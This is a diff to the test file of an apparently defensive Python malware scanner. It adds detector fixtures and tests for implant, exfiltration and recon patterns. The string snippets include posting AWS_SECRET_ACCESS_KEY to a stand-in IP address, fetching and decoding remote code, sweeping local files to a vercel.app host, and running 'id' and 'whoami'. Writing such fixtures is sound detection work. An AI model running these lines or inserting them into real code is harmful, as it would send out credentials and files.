@@ -13,6 +13,7 @@ from cordon_scanner.analysis.python.flows.implants.backdoor_writes import Conten
 from cordon_scanner.analysis.python.flows.implants.clipboard_replace import ClipboardReplace
 from cordon_scanner.analysis.python.flows.implants.cloud_leak import CloudLeak
 from cordon_scanner.analysis.python.flows.implants.persist_runs import PersistRuns
+from cordon_scanner.analysis.python.flows.implants.swept_hosting import SweptToHosting
 from cordon_scanner.analysis.python.flows.secret_sources import SecretSources
 from cordon_scanner.analysis.python.flows.sent_names import SentNames
 from cordon_scanner.analysis.python.flows.staged.computed_commands import ComputedCommands
@@ -140,6 +141,14 @@ SNIPPETS = {
     ),
     "loop over a name": "data = get()\nfor item in data:\n    exec(item)\n",
     "derived decode": ('import base64\na = base64.b64decode("cHJpbnQoMSk=")\nb = a\nexec(b)\n'),
+    "module keyed by a function name": 'import os\nos["system"]("id")\n',
+    "derived from a fetched decode": (
+        "import base64, requests\n"
+        "def load():\n"
+        '    r = requests.get("http://h.invalid/x")\n'
+        "    d = base64.b64decode(r.text)\n"
+        "    e = d.upper()\n"
+    ),
     "ip drop point": (
         "import os, requests\n"
         'requests.post("http://203.0.113.5/x", data=os.environ.get("AWS_SECRET_ACCESS_KEY"))\n'
@@ -290,3 +299,26 @@ class TestFlowFactsFromSource:
         monkeypatch.setattr(PythonFlowFacts, "dotted", lambda self, node: "os.environ")
         node = ast.parse('os.environ["COMPUTERNAME"]', mode="eval").body
         assert flow.seed(node) == PythonFlowFacts._kind("identity")
+
+
+class TestStandInsForTheLastLines:
+    def test_a_walk_with_more_reads_than_the_index_keeps_finds_nothing(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        source = (
+            "import os, requests\n"
+            'for root, dirs, files in os.walk("."):\n'
+            "    for f in files:\n"
+            "        a = open(os.path.join(root, f)).read()\n"
+            "        b = open(os.path.join(root, f)).read()\n"
+            '        requests.post("https://x.vercel.app/u", data=a)\n'
+        )
+        monkeypatch.setattr(SweptToHosting, "MAX_SEEDS", 1)
+        assert SweptToHosting.lines(ast.parse(source)) == []
+
+    def test_an_identity_command_run_through_the_files_own_helper_is_recon(self) -> None:
+        analysis = PythonAnalyzer.__new__(PythonAnalyzer)
+        analysis.HELPER_IDENTITY = True  # type: ignore[misc]
+        analysis._command_runners = {"run": 0}  # type: ignore[attr-defined]
+        call = ast.parse('run("whoami")', mode="eval").body
+        assert analysis._is_recon_call(call) is True
